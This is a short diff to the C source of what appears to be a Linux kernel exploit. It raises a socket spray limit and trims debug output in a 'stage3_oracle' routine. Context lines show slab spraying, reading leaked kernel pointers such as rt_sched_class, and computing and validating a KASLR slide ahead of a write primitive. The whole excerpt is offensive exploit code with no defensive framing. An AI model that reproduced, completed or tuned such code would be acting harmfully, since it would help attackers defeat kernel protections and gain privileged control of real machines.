@@ -47,7 +47,7 @@
 #define RC_MAGIC_VAL    0x5332583237583337ull /* "S2X27X3" */
 #define RC_IDX_OFF      0x3F8  /* per-dgram send index (unused by stage3 layout) */
 #define RC_MAX_PIDS     8192
-#define RC_MAX_SOCKS    512
+#define RC_MAX_SOCKS    4096
 
 static int g_pre_slabs = 16;
 static int g_post_slabs = 3;
@@ -1025,20 +1025,23 @@ static int stage3_oracle(uint64_t S) {
             uint64_t lleft = *(uint64_t *)(buf + S3O_OLOCK_OFF + 0x10);
             uint64_t phl = *(uint64_t *)(buf + S3O_OLOCK_OFF + S3O_PH_OFF + 0x10);
             uint64_t phr = *(uint64_t *)(buf + S3O_OLOCK_OFF + S3O_PH_OFF + 0x08);
-            printf("[s3o] HIT %s[%d] idx=%u magic=%#llx/%#llx cls=%#llx prio=%u on_rq=%u usage=%u pi_top=%#llx pi_root=%#llx pi_lm=%#llx lock_lm=%#llx ph_l=%#llx ph_r=%#llx\n",
-                   pass ? "spray" : "burst", i, idx,
-                   (unsigned long long)magic, (unsigned long long)magicS,
-                   (unsigned long long)cls, pr, orq, usg,
-                   (unsigned long long)ptop, (unsigned long long)proot,
-                   (unsigned long long)plm, (unsigned long long)lleft,
-                   (unsigned long long)phl, (unsigned long long)phr);
+            int show = (bad < 4);
+            if (show)
+                printf("[s3o] HIT %s[%d] idx=%u magic=%#llx/%#llx cls=%#llx prio=%u on_rq=%u usage=%u pi_top=%#llx pi_root=%#llx pi_lm=%#llx lock_lm=%#llx ph_l=%#llx ph_r=%#llx\n",
+                       pass ? "spray" : "burst", i, idx,
+                       (unsigned long long)magic, (unsigned long long)magicS,
+                       (unsigned long long)cls, pr, orq, usg,
+                       (unsigned long long)ptop, (unsigned long long)proot,
+                       (unsigned long long)plm, (unsigned long long)lleft,
+                       (unsigned long long)phl, (unsigned long long)phr);
             if (cls > 0xFFFFFF8000000000ULL) {
                 uint64_t slide = cls - X27_RT_SCHED_CLASS;
                 int aligned = ((slide & (X27_KASLR_SLIDE_ALIGN - 1)) == 0);
-                printf("[s3o] rt_sched_class=%#llx link=%#llx slide=%#llx 2M=%d\n",
-                       (unsigned long long)cls,
-                       (unsigned long long)X27_RT_SCHED_CLASS,
-                       (unsigned long long)slide, aligned);
+                if (show || aligned)
+                    printf("[s3o] rt_sched_class=%#llx link=%#llx slide=%#llx 2M=%d\n",
+                           (unsigned long long)cls,
+                           (unsigned long long)X27_RT_SCHED_CLASS,
+                           (unsigned long long)slide, aligned);
                 if (aligned && slide < 0x80000000ULL) {
                     uint64_t W = lleft ? lleft : phl;
                     printf("[s3o] SLIDE OK: slide=%#llx (%llu MB) W=%#llx\n"
